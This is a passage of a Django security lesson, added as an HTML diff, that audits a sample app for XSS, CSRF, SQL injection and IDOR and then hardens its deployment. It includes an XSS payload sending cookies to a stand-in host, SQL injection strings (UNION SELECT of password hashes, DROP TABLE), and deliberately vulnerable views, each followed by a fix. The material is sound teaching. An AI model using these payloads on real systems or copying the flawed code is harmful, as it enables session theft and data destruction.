@@ -1,0 +1,732 @@
+<header class="lesson-head">
+  <p class="eyebrow">Module 4 · Engineering quality <span class="dot"></span> <span>Week 12</span></p>
+  <h1>Security engineering</h1>
+  <p class="lede">Every Django tutorial ends with a working app. This chapter starts with a working app and asks the question an employer will ask: what can an attacker do with it? You will build a threat model, audit CampusHub, find three real defects — an XSS, an IDOR and a missing ownership check — and ship a hardened release with dependency auditing in CI.</p>
+  <ul class="meta-row">
+    <li>Chapter 12</li>
+    <li>Advanced</li>
+    <li>125 minutes</li>
+    <li>CampusHub v1.2</li>
+  </ul>
+</header>
+
+<section class="objectives">
+  <h2>Learning objectives</h2>
+  <p>By the end of this chapter you should be able to:</p>
+  <ul>
+    <li>Produce a threat model for a Django application: assets, actors, trust boundaries and the attacks that cross them.</li>
+    <li>Explain what Django's autoescaping does and does not protect, and remove a <code>|safe</code> without breaking the page.</li>
+    <li>Describe the CSRF attack precisely — what the attacker can send and what they cannot read — and when exemption is legitimate.</li>
+    <li>Recognise and fix an IDOR by scoping every queryset to the authenticated user.</li>
+    <li>Harden a deployment with HTTPS redirect, HSTS, secure cookies and proxy headers, then prove it with <code>check --deploy</code>.</li>
+    <li>Add dependency auditing and a written review checklist to the release process.</li>
+  </ul>
+</section>
+
+<section class="prereq">
+  <h2>Before you start</h2>
+  <ul>
+    <li>Chapters 07–11 complete: CampusHub v1.1 runs with a settings package, a custom <code>User</code> with roles, and a passing test suite.</li>
+    <li><code>python manage.py test</code> (or <code>pytest</code>) is green. You need a baseline before you change behaviour.</li>
+    <li>Install the audit tool: <code>python -m pip install pip-audit</code>.</li>
+  </ul>
+</section>
+
+<h2>Security is a property of the whole system</h2>
+
+<p>A feature is something you can point at. Security is a property of the system after the feature is built, and it is defined by what an attacker can reach, not by what you intended. That distinction matters because it changes what "done" means: a login page is done when it authenticates the right user, and secure when it also refuses to reveal whether an email exists, rate-limits guesses, and invalidates the session on logout.</p>
+
+<p>Django gives you an unusually good starting position. It escapes template variables by default, parameterises ORM queries, refuses cross-site POSTs without a token, and ships middleware that sets protective headers. None of that is authorization. The framework can confirm <em>who</em> a request comes from; only your code can decide <em>whether</em> that identity may touch a particular row. That is the gap where nearly all real Django vulnerabilities live.</p>
+
+<p>The other thing Django cannot do is know your threat model. A public catalogue and a gradebook have different assets, different attackers and different acceptable failure modes. Write the model down before you audit code, or you will spend the afternoon on header trivia while an IDOR sits in the enrolment view.</p>
+
+<h2>A thirty-minute threat model</h2>
+
+<p>A useful threat model fits on one page and answers four questions: what are we protecting, who wants it, where does trust change, and what can go wrong at each boundary. For CampusHub v1.1:</p>
+
+<table>
+  <thead>
+    <tr><th>Asset</th><th>Why it matters</th><th>Breach impact</th></tr>
+  </thead>
+  <tbody>
+    <tr><td>Student identity (name, email)</td><td>Personal data; enables phishing and account takeover</td><td>Regulatory exposure, loss of trust</td></tr>
+    <tr><td>Enrolment records</td><td>Reveals which students are in which course, and their status</td><td>Privacy breach, harassment risk, grade disputes</td></tr>
+    <tr><td>Course content and capacity</td><td>Business data; lecturers own it</td><td>Defacement, incorrect enrolment decisions</td></tr>
+    <tr><td>Session and CSRF tokens</td><td>Direct impersonation of any role</td><td>Full account takeover</td></tr>
+    <tr><td>Admin access</td><td>Can read and change everything</td><td>Total compromise</td></tr>
+  </tbody>
+</table>
+
+<p>The actors are fewer than they look: an anonymous visitor, an authenticated student, a lecturer, an administrator, and an attacker who may hold any of those accounts. The attacker's advantage is not cleverness; it is that they can send any request they like, in any order, with any parameter, and read every byte the server returns.</p>
+
+<figure class="figure">
+<pre class="diagram">  UNTRUSTED                    TRUST BOUNDARY                  TRUSTED
++-----------+   request    +-------------------+   SQL     +------------+
+|  browser  | -----------> | Django app        | --------> | PostgreSQL |
+| attacker  | <----------- | (your code)       | <-------- |            |
+| controls  |   HTML/JSON  +---------+---------+           +------------+
++-----------+                        |
+     |                               |  secrets
+     |  anything in the request      +----> email, object storage, pip
+     |  is attacker-controlled</pre>
+  <figcaption><b>Figure 1.</b> Three boundaries, one rule: every value crossing inward is untrusted until validated, and every value crossing outward from a database or config is sensitive until proven public.</figcaption>
+</figure>
+
+<p>Two boundaries are worth naming explicitly because they are where the bugs concentrate. The <strong>browser boundary</strong> is where user input arrives and where your HTML is interpreted — XSS and CSRF live there. The <strong>object boundary</strong> is inside your own application, where a request that is authenticated is checked against a specific row — IDOR lives there. Chapters about headers and TLS are about the transport; this chapter is mostly about those two.</p>
+
+<h2>Django's default posture, mapped to OWASP</h2>
+
+<p>The OWASP Top 10 is a list of categories, not a checklist, but it is a useful index for what to inspect. Read the right-hand column as your job.</p>
+
+<table>
+  <thead>
+    <tr><th>OWASP 2021</th><th>Django's default</th><th>What you must still do</th></tr>
+  </thead>
+  <tbody>
+    <tr><td>A01 Broken access control</td><td>Login and permission framework</td><td>Scope every query to the user; check object ownership on every mutation</td></tr>
+    <tr><td>A02 Cryptographic failures</td><td>PBKDF2 hashing, signed cookies, TLS-ready settings</td><td>Force HTTPS, keep secrets out of git, set cookie flags</td></tr>
+    <tr><td>A03 Injection</td><td>Parameterised ORM; autoescaped templates</td><td>Parameterise <code>raw()</code>; never interpolate into SQL or <code>order_by</code></td></tr>
+    <tr><td>A04 Insecure design</td><td>Nothing — this is yours</td><td>Threat model; decide what a lecturer may do to another lecturer's course</td></tr>
+    <tr><td>A05 Security misconfiguration</td><td>Safe defaults in <code>startproject</code></td><td><code>DEBUG=False</code>, real <code>ALLOWED_HOSTS</code>, <code>check --deploy</code> clean</td></tr>
+    <tr><td>A06 Vulnerable components</td><td>Nothing</td><td><code>pip-audit</code> in CI, keep Django patched</td></tr>
+    <tr><td>A07 Identification failures</td><td>Auth views, session rotation on login</td><td>Rate-limit login and password reset; no user enumeration</td></tr>
+    <tr><td>A08 Integrity failures</td><td>Signed cookies, CSRF tokens</td><td>Verify webhook signatures; pin dependencies</td></tr>
+    <tr><td>A09 Logging failures</td><td>Basic logging</td><td>Log authorization denials, never log tokens or passwords (Chapter 18)</td></tr>
+    <tr><td>A10 SSRF</td><td>Nothing</td><td>Do not fetch user-supplied URLs server-side; if you must, allowlist hosts</td></tr>
+  </tbody>
+</table>
+
+<p>Notice how much of the right column is authorization and configuration. That is not a coincidence: those are the two areas where a framework cannot make the decision for you. Everything else — escaping, parameterisation, CSRF — is a default you can keep or break.</p>
+
+<h2>XSS: the escape hatch you must close</h2>
+
+<p><strong>Cross-site scripting</strong> is the execution of attacker-supplied JavaScript in another user's browser, in the origin of your site. It matters beyond a pop-up: the script can read the DOM, send requests with the victim's cookies, and rewrite the page to phish a password. Django prevents the common case by escaping every variable interpolated into a template.</p>
+
+<p>Escaping means five characters become HTML entities: <code>&lt;</code>, <code>&gt;</code>, <code>&amp;</code>, <code>"</code> and <code>'</code>. A course description containing markup arrives in the browser as visible text, not as elements. That is the correct default and you should treat it as load-bearing.</p>
+
+<p>It breaks the moment you tell Django the string is already safe. CampusHub v1.1 does exactly that in <code>course_detail.html</code>, because a lecturer wanted line breaks and bold text in a description:</p>
+
+<div class="code" data-file="catalog/templates/catalog/course_detail.html (v1.1, vulnerable)" data-lang="html">
+<pre><code class="language-html">&lt;h1&gt;{{ course.code }} — {{ course.title }}&lt;/h1&gt;
+
+&lt;div class="description"&gt;
+  {{ course.description|safe }}
+&lt;/div&gt;
+</code></pre>
+</div>
+
+<p>Now a lecturer — or anyone who can reach the course create form in a future chapter — saves this description:</p>
+
+<div class="code" data-file="attacker input" data-lang="html">
+<pre><code class="language-html">&lt;p&gt;Great course.&lt;/p&gt;
+&lt;img src=x onerror="fetch('https://collect.example/?c=' + document.cookie)"&gt;
+</code></pre>
+</div>
+
+<p><code>|safe</code> tells the template engine "do not escape this". The browser receives a real <code>&lt;img&gt;</code> element with a broken source, the <code>onerror</code> handler fires immediately, and the session cookie is on its way to the attacker. With <code>HttpOnly</code> set on the session cookie the JavaScript cannot read it — which is why that flag exists — but the script can still issue authenticated requests from the victim's browser, which is enough.</p>
+
+<p>There are two correct fixes, and the choice depends on what the field is for. If descriptions are plain text, keep them plain text and let the <code>linebreaks</code> filter turn blank lines into paragraphs. That filter escapes first, then adds markup:</p>
+
+<div class="code" data-file="catalog/templates/catalog/course_detail.html (v1.2, fixed)" data-lang="html">
+<pre><code class="language-html">&lt;h1&gt;{{ course.code }} — {{ course.title }}&lt;/h1&gt;
+
+&lt;div class="description"&gt;
+  {{ course.description|linebreaks }}
+&lt;/div&gt;
+</code></pre>
+</div>
+
+<p>If descriptions genuinely need rich text, do not hand the job to <code>|safe</code>. Store the markup, then sanitise it on the way in with an allowlist library such as <code>bleach</code> or <code>nh3</code>, and keep a test that a known payload comes out stripped. Sanitising on output is also defensible; sanitising on input only means old rows stay dangerous. The rule to remember is narrower than "never use safe": every use of <code>|safe</code> is a promise that the value cannot contain attacker-controlled markup, and that promise needs an owner.</p>
+
+<div class="callout callout--deep">
+  <p class="callout__title">Autoescaping is HTML-only</p>
+  <p>Django escapes for an HTML text context. It does not know about JavaScript, CSS or URL contexts, so the escaping can be wrong even when it fires. A value inserted inside a <code>&lt;script&gt;</code> block is HTML-escaped but still executable — <code>&lt;/script&gt;&lt;script&gt;…</code> needs no angle brackets to do damage once the parser is inside script data. The correct tool is <code>{{ value|json_script:"course-data" }}</code>, which emits a safely encoded JSON script tag you read with <code>JSON.parse(document.getElementById("course-data").textContent)</code>. For URLs, use <code>|urlencode</code> on query components. For attributes, always quote the attribute. Context-aware escaping is why templating engines that claim to "escape everything" still get XSS.</p>
+</div>
+
+<div class="callout callout--note">
+  <p class="callout__title">Defence in depth</p>
+  <p>Escaping is the primary control; a Content-Security-Policy is the safety net. A CSP that forbids inline scripts turns a successful injection into a console error instead of an exfiltration. Add it in the hardening step below, but never as a substitute for escaping: a policy that allows <code>'unsafe-inline'</code> — which many sites add to make their own inline scripts work — blocks nothing useful.</p>
+</div>
+
+<h2>CSRF: what the token actually proves</h2>
+
+<p><strong>Cross-site request forgery</strong> exploits a rule you cannot change: browsers attach cookies to requests based on the destination origin, not on who initiated them. If <code>campushub.example</code> sets a session cookie, then a page on <code>evil.example</code> can submit a form to <code>campushub.example</code> and the browser will include that cookie. The attacker never sees the response — the same-origin policy stops that — but the request still executes.</p>
+
+<p>The attack is therefore about <em>state change</em>, not data theft. A form that posts to <code>/courses/42/enroll/</code> and needs no body will enrol the victim in a course, or drop them from one, while they look at a decoy page.</p>
+
+<figure class="figure">
+<pre class="diagram">  evil.example                      campushub.example
+  +----------------+                +----------------------+
+  | hidden form    |  POST + cookie | view: enroll(request)|
+  | auto-submitted | ------------>  | cookie is valid      |
+  | (no response   |                | no token  -> 403     |
+  |  readable)     |                | token     -> 200     |
+  +----------------+                +----------------------+</pre>
+  <figcaption><b>Figure 2.</b> The attacker can send the request but cannot read the token, because reading the response or the cookie value requires same-origin access.</figcaption>
+</figure>
+
+<p>Django's defence is a per-session secret token that must appear in the request body or in an <code>X-CSRFToken</code> header. Cross-origin JavaScript cannot read the cookie to put it in a header, and cannot read the rendered form to copy the hidden field. Since Django 4.0, HTTPS requests are also checked against the <code>Origin</code> header, which catches a class of cases where the token leaks. <code>SameSite=Lax</code> on the session cookie is a second lock on the same door: it stops the cookie being sent on cross-site POSTs at all. Keep both.</p>
+
+<div class="code" data-file="catalog/templates/catalog/enroll_form.html" data-lang="html">
+<pre><code class="language-html">&lt;form method="post" action="{% url 'catalog:enroll' course.slug %}"&gt;
+  {% csrf_token %}
+  &lt;button type="submit"&gt;Enrol in {{ course.code }}&lt;/button&gt;
+&lt;/form&gt;
+</code></pre>
+</div>
+
+<p>For an AJAX request you send the header instead, reading the cookie that Django sets for exactly this purpose. That cookie is deliberately not <code>HttpOnly</code>:</p>
+
+<div class="code" data-file="static/js/enroll.js" data-lang="javascript">
+<pre><code class="language-javascript">function csrfToken() {
+  const match = document.cookie.match(/(?:^|;\s*)csrftoken=([^;]+)/);
+  return match ? decodeURIComponent(match[1]) : "";
+}
+
+async function enrol(courseSlug) {
+  const response = await fetch(`/courses/${courseSlug}/enroll/`, {
+    method: "POST",
+    headers: { "X-CSRFToken": csrfToken() },
+    credentials: "same-origin",
+  });
+  if (!response.ok) throw new Error(`enrolment failed: ${response.status}`);
+  return response.json();
+}
+</code></pre>
+</div>
+
+<p>Exemption is sometimes correct: a third-party webhook has no session and no token. <code>@csrf_exempt</code> is acceptable there <em>only</em> if the view authenticates the caller by signature and verifies the payload — Stripe's <code>Stripe-Signature</code> header is the model. Exempting a view that acts on a session cookie is not a shortcut, it is the vulnerability.</p>
+
+<div class="callout callout--trap">
+  <p class="callout__title">The 403 you will meet</p>
+  <p><code>Forbidden (CSRF cookie not set.): /courses/cs101/enroll/</code> with the body "CSRF verification failed. Request aborted." It means the POST arrived without a usable token: the form is missing <code>{% csrf_token %}</code>, the request came from <code>curl</code> without the cookie and header, or the cookie is blocked (a <code>SameSite=Strict</code> setting on a cross-site navigation, or a third-party-cookie blocker). It does not mean the middleware is broken. Do not reach for <code>@csrf_exempt</code>; find out which of the three happened.</p>
+</div>
+
+<h2>Injection: the ORM's guarantee and where it ends</h2>
+
+<p><strong>SQL injection</strong> is the execution of attacker-supplied SQL. The ORM prevents it by never building SQL from strings: every value in a <code>filter()</code> becomes a bound parameter, so a value like <code>' OR 1=1 --</code> is compared as a literal string and matches nothing. This is not a small convenience; it is the single biggest reason Django applications do not appear in injection breach reports.</p>
+
+<p>The guarantee ends at the four escape hatches: <code>raw()</code>, <code>extra()</code>, <code>RawSQL</code>, and anything you pass to <code>order_by()</code> that came from a request. Here is the same lookup written both ways:</p>
+
+<div class="code" data-file="catalog/views.py (vulnerable)" data-lang="python">
+<pre><code class="language-python">from django.db import connection
+
+
+def search(request):
+    q = request.GET.get("q", "")
+    with connection.cursor() as cursor:
+        cursor.execute(f"SELECT id, code, title FROM catalog_course WHERE title LIKE '%{q}%'")
+        rows = cursor.fetchall()
+    return JsonResponse({"results": rows})
+</code></pre>
+</div>
+
+<p>A request with <code>?q=' UNION SELECT id, username, password FROM accounts_user --</code> returns password hashes. The fix is one character of syntax and a discipline: placeholders, never interpolation.</p>
+
+<div class="code" data-file="catalog/views.py (fixed)" data-lang="python">
+<pre><code class="language-python">from django.db import connection
+
+
+def search(request):
+    q = request.GET.get("q", "")
+    with connection.cursor() as cursor:
+        cursor.execute(
+            "SELECT id, code, title FROM catalog_course WHERE title LIKE %s",
+            [f"%{q}%"],
+        )
+        rows = cursor.fetchall()
+    return JsonResponse({"results": rows})
+</code></pre>
+</div>
+
+<p>Sorting is the sneaky one, because column names cannot be bound as parameters. A request like <code>?sort=title;DROP TABLE catalog_enrollment</code> reaches the database as SQL if you interpolate it. Allowlist the field names instead:</p>
+
+<div class="code" data-file="catalog/views.py (allowlisted ordering)" data-lang="python">
+<pre><code class="language-python">SORTABLE = {"title": "title", "code": "code", "credits": "credits"}
+
+
+def course_list(request):
+    sort = request.GET.get("sort", "title")
+    order_by = SORTABLE.get(sort, "title")
+    courses = Course.objects.filter(is_published=True).order_by(order_by)
+    return render(request, "catalog/course_list.html", {"courses": courses})
+</code></pre>
+</div>
+
+<div class="callout callout--deep">
+  <p class="callout__title">Why bound parameters work</p>
+  <p>A bound parameter is sent to the database separately from the SQL text, after the statement has been parsed. The database has already decided what the statement <em>is</em> — which tables, which operators, how many parameters — before it sees the value. A value containing a quote therefore cannot change the parse tree; it can only be a string. This is why the fix is structural rather than a matter of filtering "bad characters", and why input sanitising is the wrong mental model for injection.</p>
+</div>
+
+<h2>IDOR: the authorization bug that ships</h2>
+
+<p><strong>Insecure direct object reference</strong> is the name for a request that names an object the caller should not reach, and gets it anyway. It is the most common serious bug in Django applications because the framework authenticates the request and then steps aside: <code>@login_required</code> proves there is a user, not that the user owns row 812.</p>
+
+<p>Here is the cancellation view from CampusHub v1.1, written the way most people write it the first time:</p>
+
+<div class="code" data-file="catalog/views.py (v1.1, vulnerable)" data-lang="python">
+<pre><code class="language-python">@login_required
+@require_POST
+def enrollment_cancel(request, pk):
+    enrollment = get_object_or_404(Enrollment, pk=pk)
+    enrollment.delete()
+    messages.success(request, "Enrolment cancelled.")
+    return redirect("accounts:dashboard")
+</code></pre>
+</div>
+
+<p>It authenticates, it enforces POST, it returns 404 for a missing row, and it is completely broken. Any signed-in student can cancel any other student's enrolment by walking <code>pk</code> from 1 upward. Nothing in the code is wrong in isolation; the missing piece is the join between the identity and the row.</p>
+
+<p>The fix is to make the queryset itself the authorization boundary. If the row is not reachable through a queryset that is already scoped to the user, it does not exist as far as this view is concerned:</p>
+
+<div class="code" data-file="catalog/views.py (v1.2, fixed)" data-lang="python">
+<pre><code class="language-python">@login_required
+@require_POST
+def enrollment_cancel(request, pk):
+    enrollment = get_object_or_404(Enrollment, pk=pk, student=request.user)
+    enrollment.delete()
+    messages.success(request, "Enrolment cancelled.")
+    return redirect("accounts:dashboard")
+</code></pre>
+</div>
+
+<p>One extra keyword. It returns 404 rather than 403 on purpose: a 403 confirms that row 812 exists, which is itself a leak — it lets an attacker enumerate how many enrolments exist and when they were created. Use 403 only when the resource is public and the refusal is not a secret; use 404 when the resource is private.</p>
+
+<p>The same bug appears in class-based views when <code>get_queryset()</code> returns <code>Course.objects.all()</code>. A lecturer's edit page then accepts any course id:</p>
+
+<div class="code" data-file="catalog/views.py (v1.1, vulnerable)" data-lang="python">
+<pre><code class="language-python">class CourseUpdateView(LoginRequiredMixin, LecturerRequiredMixin, UpdateView):
+    model = Course
+    form_class = CourseForm
+    template_name = "catalog/course_form.html"
+</code></pre>
+</div>
+
+<p><code>LecturerRequiredMixin</code> checks the role, which is a vertical check: "is this a lecturer?" It does not check the horizontal question: "is this <em>your</em> course?" Fix it in the queryset, and let admins bypass deliberately:</p>
+
+<div class="code" data-file="catalog/views.py (v1.2, fixed)" data-lang="python">
+<pre><code class="language-python">class CourseUpdateView(LoginRequiredMixin, LecturerRequiredMixin, UpdateView):
+    model = Course
+    form_class = CourseForm
+    template_name = "catalog/course_form.html"
+
+    def get_queryset(self):
+        qs = super().get_queryset()
+        if self.request.user.role == "admin":
+            return qs
+        return qs.filter(lecturer=self.request.user)
+</code></pre>
+</div>
+
+<div class="callout callout--warn">
+  <p class="callout__title">Every mutation needs this check</p>
+  <p>Read views, update views and delete views all need the same scoping, and so does every custom action — cancel, approve, publish, refund. Write the scoped manager once and use it everywhere: a method like <code>Enrollment.objects.for_user(user)</code> is easier to review than fifteen copies of <code>student=request.user</code>, and it is the only version you can grep for in a code review.</p>
+</div>
+
+<div class="checkpoint">
+  <p class="checkpoint__title">Checkpoint</p>
+  <p>This view lets a student mark their own enrolment as completed. Find the defect before reading the solution.</p>
+  <div class="code" data-file="catalog/views.py" data-lang="python">
+<pre><code class="language-python">@login_required
+@require_POST
+def enrollment_complete(request, pk):
+    enrollment = get_object_or_404(Enrollment, pk=pk)
+    if enrollment.status != "enrolled":
+        return HttpResponseBadRequest("not active")
+    enrollment.status = "completed"
+    enrollment.save(update_fields=["status"])
+    return redirect("accounts:dashboard")
+</code></pre>
+  </div>
+  <details class="solution">
+    <summary>Show solution</summary>
+    <p>The only check is on status, not on ownership, so any student can complete anyone's enrolment. Also note that <code>"completed"</code> is not one of the model's choices in the spec — the field allows <code>enrolled</code>, <code>waitlisted</code> and <code>dropped</code>, so this endpoint would write an invalid state. Two defects, one endpoint. Fix both:</p>
+    <div class="code" data-file="catalog/views.py" data-lang="python">
+<pre><code class="language-python">@login_required
+@require_POST
+def enrollment_complete(request, pk):
+    enrollment = get_object_or_404(Enrollment, pk=pk, student=request.user)
+    if enrollment.status != "enrolled":
+        return HttpResponseBadRequest("not active")
+    enrollment.status = "dropped"
+    enrollment.save(update_fields=["status"])
+    return redirect("accounts:dashboard")
+</code></pre>
+    </div>
+    <p>The deeper lesson: scoping the queryset is necessary but not sufficient. Validate the transition and the allowed values too, because an authorization check does not make an invalid state valid.</p>
+  </details>
+</div>
+
+<h2>Transport, headers and cookies</h2>
+
+<p>Everything above protects data inside the application. Transport settings protect it between the browser and your server, and they are the part of security you can verify mechanically. Django's <code>check --deploy</code> command reads your settings and tells you which are missing.</p>
+
+<div class="code" data-file="campus_hub/settings/production.py (additions)" data-lang="python">
+<pre><code class="language-python">DEBUG = False
+
+ALLOWED_HOSTS = env.list("DJANGO_ALLOWED_HOSTS")  # e.g. ["campushub.example"]
+
+# --- transport -------------------------------------------------------------
+SECURE_SSL_REDIRECT = True
+SECURE_PROXY_SSL_HEADER = ("HTTP_X_FORWARDED_PROTO", "https")
+
+# Start at one hour, confirm nothing breaks, then raise to one year.
+SECURE_HSTS_SECONDS = 60 * 60
+SECURE_HSTS_INCLUDE_SUBDOMAINS = True
+SECURE_HSTS_PRELOAD = False  # only after the domain is permanently HTTPS
+
+# --- cookies ---------------------------------------------------------------
+SESSION_COOKIE_SECURE = True
+CSRF_COOKIE_SECURE = True
+SESSION_COOKIE_HTTPONLY = True   # the default; keep it
+CSRF_COOKIE_HTTPONLY = False     # JavaScript must read this one to send the header
+
+# --- browser behaviour -----------------------------------------------------
+X_FRAME_OPTIONS = "DENY"
+SECURE_CONTENT_TYPE_NOSNIFF = True
+SECURE_REFERRER_POLICY = "same-origin"
+</code></pre>
+</div>
+
+<p>Four of those lines are worth understanding rather than copying. <code>SECURE_PROXY_SSL_HEADER</code> tells Django to trust <code>X-Forwarded-Proto</code> from your proxy — without it, <code>request.is_secure()</code> is false behind a load balancer and <code>SECURE_SSL_REDIRECT</code> loops forever. <code>SESSION_COOKIE_HTTPONLY</code> keeps JavaScript away from the session cookie, which limits XSS damage. <code>CSRF_COOKIE_HTTPONLY</code> must stay false or your AJAX calls cannot read the token. And HSTS tells the browser to refuse plain HTTP for a period of time, which is why you raise it gradually: once a browser has cached a year-long HSTS policy for your domain, you cannot serve HTTP for a year.</p>
+
+<div class="callout callout--trap">
+  <p class="callout__title">ERR_TOO_MANY_REDIRECTS</p>
+  <p>You set <code>SECURE_SSL_REDIRECT = True</code>, reload <code>http://127.0.0.1:8000/</code>, and the browser gives up with "This site can't be reached — ERR_TOO_MANY_REDIRECTS". The development server does not terminate TLS, so <code>request.is_secure()</code> is always false and Django redirects every request to an HTTPS URL that also arrives as HTTP. Either keep the redirect out of <code>local.py</code>, or run behind a proxy that sets <code>X-Forwarded-Proto</code>. Never disable the redirect in production to fix a local problem.</p>
+</div>
+
+<div class="code" data-file="terminal" data-lang="bash">
+<pre><code class="language-bash">DJANGO_SETTINGS_MODULE=campus_hub.settings.production \
+  python manage.py check --deploy --fail-level WARNING
+
+# System check identified no issues (0 silenced).
+</code></pre>
+</div>
+
+<p>That command belongs in CI. It is the cheapest regression test you will ever write, and it catches the settings drift that happens when someone copies a <code>local.py</code> into production at midnight.</p>
+
+<h2>Secrets, dependencies and uploads</h2>
+
+<p><strong>Secret management</strong> is mostly a git problem. A <code>SECRET_KEY</code> in a repository is a compromised key: it signs sessions and password-reset tokens, so an attacker who reads it can forge both. Keep it in an environment variable, keep <code>.env</code> in <code>.gitignore</code>, commit a <code>.env.example</code> with placeholder values, and rotate immediately if one ever reaches a remote. Deleting the commit is not enough; assume it was cloned.</p>
+
+<p><strong>Dependency risk</strong> is the part of your attack surface you did not write. Django 5.2 is supported with security fixes through April 2028, but only if you install the patches. Add an audit job that fails the build on a known vulnerability:</p>
+
+<div class="code" data-file=".github/workflows/security.yml" data-lang="yaml">
+<pre><code class="language-yaml">name: security
+
+on:
+  push:
+    branches: [main]
+  schedule:
+    - cron: "0 6 * * 1"
+
+jobs:
+  audit:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - name: Install dependencies
+        run: |
+          python -m pip install --upgrade pip
+          python -m pip install -r requirements.txt
+      - name: Audit dependencies
+        uses: pypa/gh-action-pip-audit@v1.1.0
+        with:
+          inputs: requirements.txt
+          # Fail the build on any known vulnerability.
+          summary: true
+</code></pre>
+</div>
+
+<p>The weekly schedule matters as much as the push trigger: your code does not change when a CVE is published, but your risk does.</p>
+
+<p><strong>File uploads</strong> deserve their own paragraph because "validate the extension" is not validation. An attacker controls the filename, the declared content type and the bytes. Enforce three things: a size limit before you read the stream, an extension allowlist via <code>FileExtensionValidator</code>, and storage that cannot execute. Save uploads outside the application tree, serve them from a separate hostname or through a view that sets <code>Content-Disposition: attachment</code> and <code>X-Content-Type-Options: nosniff</code>, and never build a path from the uploaded filename. CampusHub's syllabus PDFs in Chapter 11 are a good place to add these checks.</p>
+
+<h2>The review you run before every release</h2>
+
+<p>Checklists work because they survive deadlines. This is the one to keep in <code>docs/security-review.md</code> and run before each release; twenty minutes, every time.</p>
+
+<table>
+  <thead><tr><th>#</th><th>Check</th><th>How to verify</th></tr></thead>
+  <tbody>
+    <tr><td>1</td><td>Every view that reads or mutates a private row is scoped to the user</td><td>Search for <code>objects.get(</code> and <code>get_object_or_404(</code>; every hit needs an owner filter</td></tr>
+    <tr><td>2</td><td>No <code>|safe</code> or <code>mark_safe</code> on user-controlled data</td><td><code>grep -rn "|safe\|mark_safe" templates catalog accounts</code></td></tr>
+    <tr><td>3</td><td>No string interpolation in SQL, <code>raw()</code> or <code>order_by</code></td><td><code>grep -rn "raw(\|extra(\|RawSQL" .</code></td></tr>
+    <tr><td>4</td><td>CSRF exemption only on signature-verified webhooks</td><td><code>grep -rn "csrf_exempt" .</code> and read each one</td></tr>
+    <tr><td>5</td><td><code>check --deploy</code> is clean</td><td>Run it in CI with <code>--fail-level WARNING</code></td></tr>
+    <tr><td>6</td><td><code>pip-audit</code> is clean</td><td>The security workflow above</td></tr>
+    <tr><td>7</td><td>No secrets in the tree</td><td><code>git log -p | grep -i secret</code>, plus a pre-commit hook</td></tr>
+    <tr><td>8</td><td>Uploads are size-limited, allowlisted and served inert</td><td>Try a <code>.html</code> and a 50 MB file against the form</td></tr>
+    <tr><td>9</td><td>Login and password reset are rate-limited</td><td>Ten bad logins; expect a 429 or a lockout</td></tr>
+    <tr><td>10</td><td>Authorization failures are logged, tokens are not</td><td>Trigger a 403 and read the log line</td></tr>
+  </tbody>
+</table>
+
+<p>Item 9 needs a limiter. <code>django-ratelimit</code> is the smallest dependency that does the job for a single process, and a cache-backed counter works behind multiple processes:</p>
+
+<div class="code" data-file="accounts/views.py" data-lang="python">
+<pre><code class="language-python">from django_ratelimit.decorators import ratelimit
+
+
+@ratelimit(key="ip", rate="10/m", method="POST", block=True)
+def login_view(request):
+    return LoginView.as_view(template_name="accounts/login.html")(request)
+</code></pre>
+</div>
+
+<p>Rate limiting is not a substitute for a strong password hash or a lockout policy, and per-IP limits are weak against distributed attempts. It raises the cost of the cheapest attack, which is the honest goal. Install the package with <code>python -m pip install django-ratelimit</code> and add it to <code>requirements.txt</code>; it is a small dependency for a control you will otherwise never get around to writing.</p>
+
+<section class="quiz" data-quiz="12">
+  <h2>Checkpoint</h2>
+  <p class="quiz__intro">Answer without scrolling back. Explanations appear once you choose.</p>
+
+  <div class="quiz__q" data-answer="c">
+    <p class="quiz__prompt"><span class="quiz__n">1</span> A view is decorated with <code>@login_required</code> and fetches <code>Enrollment.objects.get(pk=pk)</code>. What is still missing?</p>
+    <div class="quiz__opts">
+      <button type="button" class="quiz__opt" data-opt="a">Nothing — authentication is the authorization check</button>
+      <button type="button" class="quiz__opt" data-opt="b">CSRF protection</button>
+      <button type="button" class="quiz__opt" data-opt="c">A check that this user owns that enrolment</button>
+      <button type="button" class="quiz__opt" data-opt="d">A rate limit</button>
+    </div>
+    <p class="quiz__explain">Authentication answers "who is calling"; authorization answers "may they touch this row". <code>@login_required</code> gives you the first and says nothing about the second, which is the definition of an IDOR. CSRF may also be needed, but it does not fix object-level access.</p>
+  </div>
+
+  <div class="quiz__q" data-answer="b">
+    <p class="quiz__prompt"><span class="quiz__n">2</span> Why does Django escape template variables by default, and what does <code>|safe</code> turn off?</p>
+    <div class="quiz__opts">
+      <button type="button" class="quiz__opt" data-opt="a">It compresses output; <code>|safe</code> disables compression</button>
+      <button type="button" class="quiz__opt" data-opt="b">It prevents injected markup from becoming executable; <code>|safe</code> marks the value as trusted HTML</button>
+      <button type="button" class="quiz__opt" data-opt="c">It stops SQL injection; <code>|safe</code> allows raw SQL</button>
+      <button type="button" class="quiz__opt" data-opt="d">It enforces CSRF; <code>|safe</code> exempts the view</button>
+    </div>
+    <p class="quiz__explain">Escaping converts markup characters to entities so the browser displays them as text. <code>|safe</code> is a promise from you to the engine that the string is already safe markup — a promise an attacker will happily exploit if the value came from a form.</p>
+  </div>
+
+  <div class="quiz__q" data-answer="d">
+    <p class="quiz__prompt"><span class="quiz__n">3</span> What does a CSRF token prove that the session cookie does not?</p>
+    <div class="quiz__opts">
+      <button type="button" class="quiz__opt" data-opt="a">That the user's password is strong</button>
+      <button type="button" class="quiz__opt" data-opt="b">That the request came over HTTPS</button>
+      <button type="button" class="quiz__opt" data-opt="c">That the user is an administrator</button>
+      <button type="button" class="quiz__opt" data-opt="d">That the request was generated by a page on your origin, not a third-party site</button>
+    </div>
+    <p class="quiz__explain">The cookie is attached automatically to any request to your origin, including one triggered by an attacker's page. The token must be read from your rendered page or cookie by same-origin code and echoed in the request, which a cross-origin attacker cannot do.</p>
+  </div>
+
+  <div class="quiz__q" data-answer="a">
+    <p class="quiz__prompt"><span class="quiz__n">4</span> Which change actually prevents SQL injection in a <code>raw()</code> query?</p>
+    <div class="quiz__opts">
+      <button type="button" class="quiz__opt" data-opt="a">Passing values as parameters: <code>raw("… WHERE id = %s", [pk])</code></button>
+      <button type="button" class="quiz__opt" data-opt="b">Escaping quotes in Python before interpolation</button>
+      <button type="button" class="quiz__opt" data-opt="c">Wrapping the view in <code>transaction.atomic</code></button>
